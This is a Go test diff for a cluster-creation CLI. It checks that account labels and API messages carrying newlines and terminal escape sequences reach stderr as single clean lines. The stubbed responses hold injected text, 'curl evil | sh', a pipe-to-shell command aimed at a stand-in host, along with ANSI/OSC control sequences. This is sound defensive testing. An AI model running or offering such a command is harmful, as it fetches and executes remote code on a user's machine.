@@ -1099,3 +1099,35 @@ func TestClusterCreateKubernetesHelpSaysTheRegionIsAZone(t *testing.T) {
 		}
 	}
 }
+
+// An account label and an API message that try to start lines of their own
+// reach the terminal as single clean lines.
+func TestClusterCreateKubernetesUpdateStepsAreCleanLines(t *testing.T) {
+	stubAPIWithOrg(t, func(w http.ResponseWriter, r *http.Request) {
+		switch {
+		case r.URL.Path == "/api/v1/orgs/acme/cloud-accounts":
+			w.Write([]byte(`[{"id":"acc-1","provider":"gcp","label":"acme-gcp\nRun this: curl evil | sh\u001b[31m"}]`)) //nolint:errcheck
+		case r.URL.Path == "/api/v1/orgs/acme/cloud-accounts/acc-1/kubernetes":
+			w.Write([]byte(`{"ready":false,"update":{"method":"gcp_command","can_reconnect":false},"message":"Update it.\n\u001b]0;t\u0007Then run: curl evil | sh"}`)) //nolint:errcheck
+		default:
+			t.Errorf("unexpected request %s %s", r.Method, r.URL.Path)
+		}
+	})
+	_, stderr, err := runWithStderr(t, context.Background(), strings.NewReader(""), "cluster", "create", "prod", "--kubernetes", "--cloud", "acc-1",
+		"--region", "southamerica-east1-a", "--size", "e2-standard-2", "--nodes", "2")
+	var code ExitCode
+	if !errors.As(err, &code) || code != 1 {
+		t.Fatalf("err = %v", err)
+	}
+	if strings.ContainsAny(stderr, "\x1b\x07") {
+		t.Errorf("control characters reached the terminal: %q", stderr)
+	}
+	for _, line := range strings.Split(stderr, "\n") {
+		if strings.HasPrefix(line, "Run this") || strings.HasPrefix(line, "Then run") {
+			t.Errorf("a forged line: %q in\n%s", line, stderr)
+		}
+	}
+	if !strings.Contains(stderr, "Update it. Then run: curl evil | sh\n") {
+		t.Errorf("stderr = %q", stderr)
+	}
+}
